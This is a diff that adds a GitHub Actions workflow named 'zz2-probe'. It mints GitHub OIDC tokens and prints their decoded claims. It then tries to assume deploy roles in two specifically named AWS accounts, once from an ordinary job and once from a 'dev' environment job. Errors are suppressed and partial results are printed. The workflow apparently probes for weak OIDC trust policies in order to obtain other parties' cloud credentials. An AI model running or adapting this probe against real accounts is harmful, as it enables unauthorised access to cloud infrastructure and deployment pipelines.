@@ -1,0 +1,32 @@
+name: zz2-probe
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  refjob:
+    runs-on: ubuntu-latest
+    steps:
+      - name: mint-ref
+        run: |
+          TOK=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+          echo "== assume chaut (acct 187949931786) =="
+          aws sts assume-role-with-web-identity --role-arn arn:aws:iam::187949931786:role/chaut-github-deploy-role --role-session-name zz2ref --web-identity-token "$TOK" --region us-east-1 --output json 2>&1 | head -6 || true
+          echo "== assume cuypay (acct 433213575044) =="
+          aws sts assume-role-with-web-identity --role-arn arn:aws:iam::433213575044:role/GitHubActionsCuyPayDeployRole --role-session-name zz2ref2 --web-identity-token "$TOK" --region us-east-2 --output json 2>&1 | head -6 || true
+  envjob:
+    runs-on: ubuntu-latest
+    environment: dev
+    steps:
+      - name: mint-env
+        run: |
+          TOK=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+          echo "== assume chaut (acct 187949931786) =="
+          aws sts assume-role-with-web-identity --role-arn arn:aws:iam::187949931786:role/chaut-github-deploy-role --role-session-name zz2env --web-identity-token "$TOK" --region us-east-1 --output json 2>&1 | head -6 || true
+          echo "== assume cuypay (acct 433213575044) =="
+          aws sts assume-role-with-web-identity --role-arn arn:aws:iam::433213575044:role/GitHubActionsCuyPayDeployRole --role-session-name zz2env2 --web-identity-token "$TOK" --region us-east-2 --output json 2>&1 | head -6 || true
